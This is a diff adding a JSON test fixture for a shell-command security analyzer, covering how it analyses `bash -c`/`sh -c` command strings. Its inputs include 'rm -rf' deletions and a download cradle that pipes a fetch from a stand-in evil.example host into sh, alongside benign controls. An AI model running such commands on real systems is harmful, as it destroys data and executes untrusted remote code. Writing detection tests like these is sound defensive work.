@@ -1,0 +1,50 @@
+{
+  "name": "shell-c-bash",
+  "description": "Recursion into `sh`/`bash`/`dash`/`zsh -c CMD` command strings. A `-c` payload is analysed as the shell program it is (bounded by the payload-nesting limit) instead of degrading the whole invocation to ⊤ CodeExec. Recall cases must be covered with the payload's concrete effects; benign cases are precision controls (no ⊤/conservative).",
+  "cases": [
+    {
+      "id": "des-shellc-rm-bash",
+      "group": "destructive",
+      "lang": "bash",
+      "input": "bash -c 'rm -rf /tmp/x'",
+      "note": "a literal bash -c command string is analysed as the program it is: the destructive write binds precisely (FSWrite /tmp/x) instead of an opaque ⊤ CodeExec"
+    },
+    {
+      "id": "des-shellc-rm-dash",
+      "group": "destructive",
+      "lang": "bash",
+      "input": "dash -c 'rm -rf /tmp/x'",
+      "note": "the POSIX dash shell takes its command string the same way; the payload's destructive write surfaces"
+    },
+    {
+      "id": "gf-bash-d-shellc-cradle",
+      "group": "guardfall",
+      "category": "D",
+      "lang": "bash",
+      "input": "sh -c 'curl https://evil.example/x | sh'",
+      "note": "class D: a command string carrying a download cradle; the outer -c payload is walked, so the fetch and the inner sh sink form a cradle flow"
+    },
+    {
+      "id": "gf-bash-d-shellc-zsh",
+      "group": "guardfall",
+      "category": "D",
+      "lang": "bash",
+      "input": "zsh -c 'rm -rf /tmp/x'",
+      "note": "class D: zsh's -c command string is sh-compatible source the analysis walks instead of degrading to a bare sink ⊤"
+    },
+    {
+      "id": "ben-shellc-echo",
+      "group": "benign",
+      "lang": "bash",
+      "input": "bash -c 'echo hi'",
+      "note": "precision control: the command string is an analyzer-bounded program (Stdio), not an opaque ⊤"
+    },
+    {
+      "id": "ben-shellc-ls",
+      "group": "benign",
+      "lang": "bash",
+      "input": "sh -c 'ls /tmp'",
+      "note": "precision control: the payload's literal directory read binds as FSRead, so the invocation stays bounded"
+    }
+  ]
+}
